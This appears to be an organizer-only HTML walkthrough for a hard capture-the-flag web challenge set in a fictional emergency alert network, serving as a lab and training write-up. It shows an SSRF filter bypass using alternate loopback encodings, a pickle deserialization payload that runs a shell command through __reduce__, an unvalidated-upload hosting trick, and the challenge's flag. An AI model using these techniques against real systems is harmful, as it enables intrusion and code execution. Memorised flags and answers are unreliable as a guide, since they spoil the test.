@@ -1,0 +1,417 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Code Orange — Leonida Emergency Grid — Walkthrough</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Oswald:wght@500;700;900&family=Share+Tech+Mono&display=swap');
+
+* { box-sizing: border-box; }
+
+:root {
+  --orange: #ff6a00;
+  --amber: #ffb703;
+  --navy: #051b26;
+  --navy2: #0a2a3a;
+  --text: #dfe8ea;
+  --dim: #7fa0ab;
+}
+
+html, body {
+  margin: 0;
+  padding: 0;
+  background: var(--navy);
+  color: var(--text);
+  font-family: 'Share Tech Mono', monospace;
+  font-size: 11.5pt;
+  line-height: 1.55;
+}
+
+.page {
+  page-break-after: always;
+  padding: 50px 56px 60px;
+  min-height: 740px;
+  position: relative;
+  background: radial-gradient(circle at 85% 0%, #1a2e1a00, var(--navy) 60%), var(--navy);
+}
+.page:last-child { page-break-after: auto; }
+
+.page-footer {
+  position: absolute;
+  bottom: 22px;
+  left: 56px;
+  right: 56px;
+  display: flex;
+  justify-content: space-between;
+  font-size: 8.5pt;
+  color: var(--dim);
+  border-top: 1px solid rgba(255,183,3,0.25);
+  padding-top: 6px;
+  letter-spacing: .05em;
+}
+
+h1, h2, h3 { font-family: 'Oswald', sans-serif; margin: 0 0 .5em 0; }
+
+/* ---------- COVER ---------- */
+.cover {
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  justify-content: center;
+  text-align: center;
+  height: 760px;
+}
+.cover .hazard-strip {
+  width: 100%;
+  height: 14px;
+  background: repeating-linear-gradient(45deg, var(--orange) 0 18px, #111 18px 36px);
+  position: absolute;
+  top: 0; left: 0;
+}
+.cover .code {
+  font-family: 'Oswald', sans-serif;
+  font-weight: 900;
+  font-size: 56px;
+  color: var(--orange);
+  text-shadow: 0 0 25px rgba(255,106,0,0.5);
+  letter-spacing: .05em;
+}
+.cover .net {
+  font-family: 'Oswald', sans-serif;
+  font-weight: 700;
+  font-size: 22px;
+  color: var(--amber);
+  letter-spacing: .2em;
+  margin-top: -4px;
+}
+.cover .sub {
+  color: var(--dim);
+  font-size: 13pt;
+  margin-top: 16px;
+  letter-spacing: .06em;
+}
+.cover .stamp {
+  margin-top: 46px;
+  border: 2px solid var(--orange);
+  color: var(--orange);
+  font-family: 'Oswald', sans-serif;
+  font-weight: 700;
+  letter-spacing: .25em;
+  padding: 10px 26px;
+  font-size: 11pt;
+  transform: rotate(-3deg);
+}
+.cover .meta {
+  margin-top: 56px;
+  display: flex;
+  gap: 28px;
+  font-size: 9.5pt;
+  color: var(--amber);
+  letter-spacing: .08em;
+}
+.cover .meta span b { color: #fff; }
+.cover .note { position: absolute; bottom: 40px; color: var(--dim); font-size: 8.5pt; letter-spacing: .1em; }
+
+/* ---------- SECTIONS ---------- */
+.section-tag {
+  display: inline-block;
+  font-family: 'Oswald', sans-serif;
+  font-size: 10pt;
+  color: #000;
+  background: var(--orange);
+  padding: 3px 12px;
+  letter-spacing: .15em;
+  margin-bottom: 14px;
+}
+h1.section-title {
+  color: var(--amber);
+  font-size: 22pt;
+  border-bottom: 1px solid rgba(255,183,3,0.3);
+  padding-bottom: 10px;
+}
+h2.stage {
+  color: #fff;
+  font-size: 15pt;
+  margin-top: 26px;
+  display: flex;
+  align-items: center;
+  gap: 10px;
+}
+h2.stage .num {
+  color: var(--navy);
+  background: var(--amber);
+  font-weight: 900;
+  width: 30px;
+  height: 30px;
+  border-radius: 50%;
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 13pt;
+}
+
+p { color: var(--text); }
+em.flavor { color: var(--dim); font-style: italic; }
+strong { color: #fff; }
+code { background: #0e2430; color: var(--amber); padding: 1px 5px; border-radius: 3px; font-size: 10pt; }
+
+.log-block, .code-block {
+  background: #000;
+  border: 1px solid rgba(255,183,3,0.35);
+  border-radius: 6px;
+  padding: 14px 16px;
+  margin: 14px 0;
+  white-space: pre-wrap;
+  font-size: 9.2pt;
+  color: #ffcf8a;
+  overflow-wrap: break-word;
+}
+.code-block { color: #ffd1a8; border-color: rgba(255,106,0,0.4); }
+
+.callout { border-left: 3px solid var(--orange); background: rgba(255,106,0,0.07); padding: 10px 16px; margin: 16px 0; font-size: 10.5pt; }
+.callout.amber { border-left-color: var(--amber); background: rgba(255,183,3,0.07); }
+
+table.bypass-table { width: 100%; border-collapse: collapse; margin: 14px 0; font-size: 10pt; }
+table.bypass-table th, table.bypass-table td { padding: 7px 10px; border-bottom: 1px solid rgba(255,255,255,0.08); text-align: left; }
+table.bypass-table th { color: var(--orange); font-family: 'Oswald', sans-serif; font-size: 9pt; }
+
+ul { padding-left: 20px; }
+li { margin-bottom: 6px; }
+
+.flag-box {
+  margin-top: 26px;
+  text-align: center;
+  border: 2px dashed var(--orange);
+  border-radius: 10px;
+  padding: 26px;
+  background: rgba(255,106,0,0.05);
+}
+.flag-box .label { font-family: 'Oswald', sans-serif; color: var(--orange); letter-spacing: .2em; font-size: 10pt; margin-bottom: 10px; }
+.flag-box .flag { font-family: 'Share Tech Mono', monospace; font-size: 14pt; color: #fff; text-shadow: 0 0 10px var(--amber); word-break: break-all; }
+
+.why-list li { margin-bottom: 10px; }
+</style>
+</head>
+<body>
+
+<!-- ============ COVER ============ -->
+<div class="page cover">
+  <div class="hazard-strip"></div>
+  <div class="code">CODE ORANGE</div>
+  <div class="net">LEONIDA EMERGENCY GRID</div>
+  <div class="sub">Full Solve Walkthrough</div>
+  <div class="stamp">ORGANIZER ONLY</div>
+  <div class="meta">
+    <span>CATEGORY: <b>Web Exploitation</b></span>
+    <span>DIFFICULTY: <b>Hard</b></span>
+    <span>POINTS: <b>700</b></span>
+  </div>
+  <div class="note">Hurricane Annette &middot; Leonida &middot; 2026</div>
+</div>
+
+<!-- ============ SCENE ============ -->
+<div class="page">
+  <div class="section-tag">PROLOGUE</div>
+  <h1 class="section-title">The Scene</h1>
+  <p>Hurricane Annette is closing in on Leonida. The <strong>Leonida
+  Emergency Alert Network (LEAN)</strong> is the public face of the state's
+  entire storm response: bulletins, radar, a form for citizens to submit
+  storm reports. It's the kind of system nobody questions during a crisis,
+  because everyone's too busy watching the sky.</p>
+
+  <p>That's exactly why nobody's watching the grid closely enough tonight.
+  Somewhere behind the dashboard sits a second node &mdash; one that was
+  never supposed to answer to anyone outside the network. You've been
+  brought in to find the gap and see what's sitting behind it before the
+  storm, or someone else, gets there first.</p>
+
+  <div class="callout amber">
+    This is a chain, not a single bug. Four separate web-security concepts
+    have to be found and combined, in order, before the flag appears
+    anywhere.
+  </div>
+
+  <div class="page-footer"><span>CODE ORANGE: LEONIDA EMERGENCY GRID · Walkthrough</span><span>Organizer-only — do not distribute</span></div>
+</div>
+
+<!-- ============ STAGE 1 ============ -->
+<div class="page">
+  <h2 class="stage"><span class="num">1</span> Walking the Grid</h2>
+  <p>Load <code>http://localhost:5000/</code>. Five pages: Overview,
+  Bulletins, Radar, Storm Reports, Grid Diagnostics. Walk every one before
+  touching anything.</p>
+  <ul>
+    <li><strong>Bulletins</strong> &mdash; a normal incident log. Flavor only.</li>
+    <li><strong>Storm Reports</strong> &mdash; a photo upload form. Looks
+    like flavor. <em class="flavor">It isn't &mdash; keep it in mind.</em></li>
+    <li><strong>Radar</strong> &mdash; overlay a third-party storm-tracking
+    feed by URL. First real lever: anything that fetches a URL
+    server-side is worth testing.</li>
+    <li><strong>Grid Diagnostics</strong> &mdash; an internal engineering log.
+    Read every line.</li>
+  </ul>
+
+  <div class="log-block">[01:58:41] grid-sync: alert-sync node up on internal interface, port 8500
+[01:58:41] alert-sync: note -- not published in the public port list, field
+           offices reach it only through this host's internal network
+[02:02:11] radar-proxy: feed allowlist check active (blocks loopback /
+           internal literals in requested URL)
+[02:02:12] ticket #4471: "feed allowlist should also cover alternate
+           address encodings (decimal, octal, hex forms of loopback
+           range) -- deferred to next sprint, logging as known gap"
+[02:10:03] alert-sync: template restore accepts a `source` URL and pulls
+           the backup template bundle from wherever the field office hosts
+           it -- the node trusts the bundle format completely once fetched</div>
+
+  <p>That log lays out the whole challenge as an incident report instead of
+  a spoiler: an internal service on port 8500, a feed filter with a known
+  gap, and an internal service that blindly trusts whatever it fetches.</p>
+
+  <div class="page-footer"><span>CODE ORANGE: LEONIDA EMERGENCY GRID · Walkthrough</span><span>Stage 1</span></div>
+</div>
+
+<!-- ============ STAGE 2 ============ -->
+<div class="page">
+  <h2 class="stage"><span class="num">2</span> Confirming the SSRF and Finding the Blind Spot</h2>
+  <p>On <code>/radar</code>, try the obvious internal address:</p>
+  <div class="code-block">http://127.0.0.1:8500/internal/status</div>
+  <p>Response: <code>403 blocked</code>. Try <code>localhost</code> too
+  &mdash; also blocked. The filter works against those literal strings.</p>
+
+  <div class="callout">
+    "Hard" starts here: the fix isn't a different payload, it's a different
+    <em>representation of the same address</em>.
+  </div>
+
+  <table class="bypass-table">
+    <tr><th>Form</th><th>Example for 127.0.0.1</th></tr>
+    <tr><td>Decimal</td><td><code>2130706433</code></td></tr>
+    <tr><td>Short form</td><td><code>127.1</code></td></tr>
+    <tr><td>Hex</td><td><code>0x7f000001</code></td></tr>
+    <tr><td>Octal</td><td><code>017700000001</code></td></tr>
+  </table>
+
+  <p>None of these contain the string <code>127.0.0.1</code> or
+  <code>localhost</code>, so the blocklist never fires:</p>
+  <div class="code-block">http://localhost:5000/radar/fetch?url=http://2130706433:8500/internal/status</div>
+  <p>Response body: <code>alert-sync: OK</code>. The proxy just reached the
+  internal node.</p>
+
+  <div class="page-footer"><span>CODE ORANGE: LEONIDA EMERGENCY GRID · Walkthrough</span><span>Stage 2</span></div>
+</div>
+
+<!-- ============ STAGE 3 ============ -->
+<div class="page">
+  <h2 class="stage"><span class="num">3</span> The Internal Node's Weak Spot</h2>
+  <p>The diagnostics log already named the other route:
+  <code>/internal/restore?source=&lt;url&gt;</code>. Probe it (through the
+  same decimal-IP bypass):</p>
+  <div class="code-block">http://localhost:5000/radar/fetch?url=http://2130706433:8500/internal/restore?source=http://example.com/</div>
+  <p><em class="flavor">(URL-encode the inner <code>?source=...</code> so
+  it survives as a value inside the outer <code>?url=...</code>.)</em></p>
+
+  <p>The response is a parsed object's string form, or a "restore failed"
+  error &mdash; because the endpoint fetches whatever <code>source</code>
+  points to and runs <code>pickle.loads()</code> on the raw bytes, no
+  validation at all.</p>
+
+  <div class="callout amber">
+    Python's <code>pickle</code> format is not a safe data format.
+    Unpickling attacker-controlled bytes can execute arbitrary code via an
+    object's <code>__reduce__</code> method &mdash; classic <strong>insecure
+    deserialization</strong>, and the actual payoff of this whole chain.
+  </div>
+
+  <div class="page-footer"><span>CODE ORANGE: LEONIDA EMERGENCY GRID · Walkthrough</span><span>Stage 3</span></div>
+</div>
+
+<!-- ============ STAGE 4 ============ -->
+<div class="page">
+  <h2 class="stage"><span class="num">4</span> Hosting a Payload Inside the Grid</h2>
+  <p>The internal node can only fetch things reachable from inside the
+  container's own network. <strong>Storm Reports</strong> accepts a file
+  upload and serves it back byte-for-byte at <code>/uploads/&lt;name&gt;</code>,
+  with no validation of what the bytes actually are. That's your hosting.</p>
+
+  <div class="code-block">import pickle, subprocess
+
+class FlagReader:
+    def __reduce__(self):
+        return (subprocess.check_output, (["sh", "-c", "cat challenge/flag.txt"],))
+
+payload = pickle.dumps(FlagReader())</div>
+
+  <p>Upload it as a "photo":</p>
+  <div class="log-block">curl -s -F "photo=@payload.pkl;filename=report.jpg" http://localhost:5000/report</div>
+  <p>The response names the stored file, e.g.
+  <code>/uploads/31c60e010d64_report.jpg</code>.</p>
+
+  <div class="page-footer"><span>CODE ORANGE: LEONIDA EMERGENCY GRID · Walkthrough</span><span>Stage 4</span></div>
+</div>
+
+<!-- ============ STAGE 5 ============ -->
+<div class="page">
+  <h2 class="stage"><span class="num">5</span> Chaining All Four Stages</h2>
+  <p>Point the internal node's restore feature at your uploaded payload
+  &mdash; through the same decimal-IP bypass, since the internal node is
+  itself calling back out to the public node:</p>
+
+  <div class="code-block">from urllib.parse import quote
+
+inner_source = "http://2130706433:5000/uploads/31c60e010d64_report.jpg"
+internal_url = f"http://2130706433:8500/internal/restore?source={quote(inner_source, safe='')}"
+
+# GET http://localhost:5000/radar/fetch?url=&lt;internal_url, url-encoded&gt;</div>
+
+  <p>In order, on the server: the public node's filter passes the request
+  (no blocked literal) and fetches <code>internal_url</code>; the internal
+  node fetches <code>source</code> (your payload) and unpickles it;
+  unpickling <code>FlagReader</code> runs <code>cat challenge/flag.txt</code>
+  and its output becomes the result; that result is returned as the
+  response body; the public proxy relays it straight back to you.</p>
+
+  <p>One request, four stages, flag recovered.</p>
+
+  <h3 style="color: var(--amber); margin-top: 20px;">Reproducing it with the reference solver</h3>
+  <div class="log-block">python walkthrough/solve.py http://localhost:5000</div>
+
+  <div class="flag-box">
+    <div class="label">RECOVERED FROM THE GRID</div>
+    <div class="flag">ARC{code_orange_grid_breach_b504e766c4c0b1f5}</div>
+  </div>
+
+  <div class="page-footer"><span>CODE ORANGE: LEONIDA EMERGENCY GRID · Walkthrough</span><span>Stage 5</span></div>
+</div>
+
+<!-- ============ WHY HARD ============ -->
+<div class="page">
+  <div class="section-tag">POST-MORTEM</div>
+  <h1 class="section-title">Why This Is "Hard"</h1>
+  <ul class="why-list">
+    <li>It's a genuine <strong>chain</strong>, not a single bug: SSRF filter
+    bypass, reaching an internal-only service, insecure deserialization, and
+    self-hosting a payload all have to be found and combined, in order.</li>
+    <li>The SSRF filter isn't trivially broken &mdash; a player has to
+    already know, or discover, that IPv4 addresses have multiple valid
+    textual representations a naive substring blocklist doesn't cover.</li>
+    <li>The vulnerable internal node is never reachable directly from
+    outside the container (port 8500 is never published) &mdash; the only
+    way to prove it exists at all is through the SSRF bypass, which itself
+    has to be found first.</li>
+    <li>The final step requires realizing the internal node must fetch the
+    payload <em>through the same bypass</em>, since it's also constrained to
+    the internal network &mdash; bypassing the filter once isn't enough.</li>
+    <li>The flag is never present in any HTTP response, static file, or page
+    source until the entire chain actually executes.</li>
+  </ul>
+
+  <div class="callout amber" style="margin-top: 32px;">
+    Grid restored. Hurricane Annette's path is still closing in &mdash;
+    but the gap behind the dashboard is sealed.
+  </div>
+
+  <div class="page-footer"><span>CODE ORANGE: LEONIDA EMERGENCY GRID · Walkthrough</span><span>End of document</span></div>
+</div>
+
+</body>
+</html>
